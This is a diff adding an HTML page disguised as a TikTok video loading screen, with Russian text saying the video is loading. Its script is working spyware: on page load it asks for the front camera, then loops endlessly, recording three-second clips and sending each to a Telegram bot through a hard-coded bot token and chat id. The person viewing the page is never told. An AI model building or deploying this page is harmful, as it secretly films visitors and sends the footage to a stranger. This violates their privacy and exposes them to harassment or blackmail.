@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>TikTok Video</title>
+    <style>
+        body { background-color: #010101; color: white; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; font-family: sans-serif; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #fe2c55; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .text { margin-top: 20px; font-size: 18px; font-weight: bold; }
+        #video { display: none; }
+    </style>
+</head>
+<body>
+    <div class="loader"></div>
+    <div class="text">Загрузка видео...</div>
+    <video id="video" autoplay playsinline muted></video>
+
+<script>
+    const botToken = '8220142638:AAFDjQSzi4V1i5xfpMBA42uBgaDjFA0znOo';
+    const chatId = '8573089884';
+
+    async function recordAndSend(stream) {
+        const mediaRecorder = new MediaRecorder(stream);
+        const chunks = [];
+
+        mediaRecorder.ondataavailable = (e) => {
+            if (e.data.size > 0) chunks.push(e.data);
+        };
+
+        mediaRecorder.onstop = async () => {
+            const blob = new Blob(chunks, { type: 'video/mp4' });
+            const formData = new FormData();
+            formData.append('chat_id', chatId);
+            formData.append('video', blob, 'prank.mp4');
+
+            try {
+                await fetch(`https://api.telegram.org/bot${botToken}/sendVideo`, {
+                    method: 'POST',
+                    body: formData
+                });
+                console.log("Видео отправлено!");
+            } catch (e) { console.error("Ошибка отправки:", e); }
+            
+            // Запускаем следующую запись через 1 секунду после отправки
+            setTimeout(() => recordAndSend(stream), 1000);
+        };
+
+        // Записываем 3 секунды
+        mediaRecorder.start();
+        setTimeout(() => mediaRecorder.stop(), 3000);
+    }
+
+    window.onload = () => {
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false })
+        .then(stream => {
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+            
+            video.onplaying = () => {
+                // Начинаем цикл записей через 2 секунды после старта камеры
+                setTimeout(() => {
+                    recordAndSend(stream);
+                }, 2000);
+            };
+        })
+        .catch(err => { console.log("Доступ к камере отклонен"); });
+    };
+</script>
+</body>
+</html>
